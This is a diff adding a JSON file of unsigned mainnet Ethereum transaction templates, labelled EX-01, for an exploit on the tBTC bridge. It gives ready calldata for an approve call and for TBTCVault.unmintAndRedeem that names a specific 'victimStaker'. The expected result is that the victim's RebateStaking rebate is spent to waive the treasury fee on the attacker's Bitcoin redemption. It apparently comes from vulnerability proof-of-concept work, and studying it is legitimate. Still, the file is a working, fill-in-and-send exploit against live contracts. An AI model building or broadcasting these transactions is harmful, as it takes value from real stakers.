@@ -1,0 +1,61 @@
+{
+ "chain_id": 1,
+ "pinned_block": 26682323,
+ "note": "Unsigned transaction data templates for EX-01 at block 26682323. Replace redeemerOutputScript with YOUR OWN fresh Bitcoin P2WPKH/P2PKH script and amount/victim as needed. Approve + unmintAndRedeem must be sent sequentially from the same tBTC holder. Do not use with any key in a file; populate nonce/gas/fees from your RPC. Foundry script BroadcastRedeem.s.sol is the preferred path.",
+ "mainnet_contracts": {
+  "TBTC": "0x18084fbA666a33d37592fA2633fD49a74DD93a88",
+  "TBTCVault": "0x9C070027cdC9dc8F82416B2e5314E11DFb4FE3CD",
+  "Bridge": "0x5e4861a80B55f035D899f66772117F00FA0E8e7B",
+  "RebateStaking": "0x0184739C32edc3471D3e4860c8E39a5f3Ff85A45"
+ },
+ "defaults": {
+  "attacker": "0x0000000000000000000000000000000000000000 (replace with sender)",
+  "victimStaker": "0x161537090510614dB39D451c84916E7A111464bc",
+  "walletPubkeyHash": "0x08e48c9d5929486d945594fe9a8fa465ab608f1d",
+  "mainUtxoInternalTxHash": "0xe331773fa29de036e722b8ada2afb1d534e8391669f67ed46b3dc2b313d53c23",
+  "mainUtxoIndex": 0,
+  "mainUtxoValueSat": 202091080425,
+  "redeemAmountSat": 1240000000,
+  "redeemAmountTbtcWei": "12400000000000000000",
+  "redeemerOutputScriptPlaceholder": "0x1600141111111111111111111111111111111111111111",
+  "expectedFeeWaivedSat": 2480000,
+  "redemptionKeyForPlaceholderScript": "0x24a0cc3285343c8617fef620a7a25854f9eb297cb2406ecb7183ceebf4c5be9a"
+ },
+ "transactions": [
+  {
+   "step": 1,
+   "name": "approve TBTC to TBTCVault",
+   "from": "<attacker address>",
+   "to": "0x18084fbA666a33d37592fA2633fD49a74DD93a88",
+   "value": "0x0",
+   "nonce": "<fetch>",
+   "gas": "<estimate ~60000>",
+   "maxFeePerGas": "<fetch current>",
+   "maxPriorityFeePerGas": "<fetch current>",
+   "data": "0x095ea7b30000000000000000000000009c070027cdc9dc8f82416b2e5314e11dfb4fe3cd000000000000000000000000000000000000000000000000ac15a64d4ed80000",
+   "expected": "ERC20 allowance(attacker, TBTCVault) >= amount",
+   "unsigned_eip1559_rlp_hex_placeholders": "0x02f8640180808082ea609418084fba666a33d37592fa2633fd49a74dd93a8880b844095ea7b30000000000000000000000009c070027cdc9dc8f82416b2e5314e11dfb4fe3cd000000000000000000000000000000000000000000000000ac15a64d4ed80000c0",
+   "rlp_note": "Unsigned EIP-1559 signing payload with nonce=0 and fee fields=0 placeholders; replace nonce/maxFee/maxPriorityFee before signing. Never sign with a key stored in a file."
+  },
+  {
+   "step": 2,
+   "name": "TBTCVault.unmintAndRedeem(amount, redemptionData)",
+   "from": "<attacker address>",
+   "to": "0x9C070027cdC9dc8F82416B2e5314E11DFb4FE3CD",
+   "value": "0x0",
+   "nonce": "<fetch>",
+   "gas": "<estimate ~1100000, use 1500000>",
+   "maxFeePerGas": "<fetch current>",
+   "maxPriorityFeePerGas": "<fetch current>",
+   "data": "0x53dce4df000000000000000000000000000000000000000000000000ac15a64d4ed8000000000000000000000000000000000000000000000000000000000000000000400000000000000000000000000000000000000000000000000000000000000100000000000000000000000000161537090510614db39d451c84916e7a111464bc08e48c9d5929486d945594fe9a8fa465ab608f1d000000000000000000000000e331773fa29de036e722b8ada2afb1d534e8391669f67ed46b3dc2b313d53c2300000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000002f0d912ae900000000000000000000000000000000000000000000000000000000000000c000000000000000000000000000000000000000000000000000000000000000171600141111111111111111111111111111111111111111000000000000000000",
+   "expected": "pendingRedemptions(redemptionKey).treasuryFee == 0, redeemer == victim, requestedAmount == redeemAmountSat; victim getAvailableRebate decreases by expectedFeeWaivedSat; RebateStaking getRebateLength(victim) increases by 1",
+   "unsigned_eip1559_rlp_hex_placeholders": "0x02f90186018080808316e360949c070027cdc9dc8f82416b2e5314e11dfb4fe3cd80b9016453dce4df000000000000000000000000000000000000000000000000ac15a64d4ed8000000000000000000000000000000000000000000000000000000000000000000400000000000000000000000000000000000000000000000000000000000000100000000000000000000000000161537090510614db39d451c84916e7a111464bc08e48c9d5929486d945594fe9a8fa465ab608f1d000000000000000000000000e331773fa29de036e722b8ada2afb1d534e8391669f67ed46b3dc2b313d53c2300000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000000002f0d912ae900000000000000000000000000000000000000000000000000000000000000c000000000000000000000000000000000000000000000000000000000000000171600141111111111111111111111111111111111111111000000000000000000c0",
+   "rlp_note": "Unsigned EIP-1559 signing payload with nonce=0 and fee fields=0 placeholders; replace nonce/maxFee/maxPriorityFee before signing. Never sign with a key stored in a file."
+  }
+ ],
+ "post_checks": [
+  "Bridge.pendingRedemptions(redemptionKey): treasuryFee=0, redeemer=victim, requestedAmount=redeemAmountSat",
+  "RebateStaking.getAvailableRebate(victim) decreased by redeemAmountSat/500",
+  "Bitcoin wallet will pay redeemAmountSat minus BTC tx fee (<=100000 sat max) to redeemerOutputScript; wait for off-chain tBTC wallet processing (timeout 2246400s = 26 days)."
+ ]
+}
